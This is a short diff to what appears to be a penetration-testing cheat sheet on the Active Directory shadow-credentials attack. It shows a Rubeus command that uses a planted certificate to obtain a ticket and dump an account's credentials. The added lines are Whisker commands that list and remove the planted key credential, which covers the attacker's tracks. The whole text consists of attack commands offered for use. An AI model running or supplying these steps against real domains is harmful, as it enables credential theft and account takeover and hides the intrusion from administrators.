@@ -39,3 +39,17 @@ get-netcomputer <target>
 ```
 Rubeus.exe asktgt /user:<target> /certificate:<certificate> /password:<password> /domain:<domain> /dc:<dc> /getcredentials /show /nowrap
 ```
+
+# Step three - Clean up
+
+* Get the deviceID:
+
+```
+Whisker.exe list /target:<target>
+```
+
+* Remove it:
+
+```
+Whisker.exe remove /target:<target> /deviceid:<deviceid>
+```
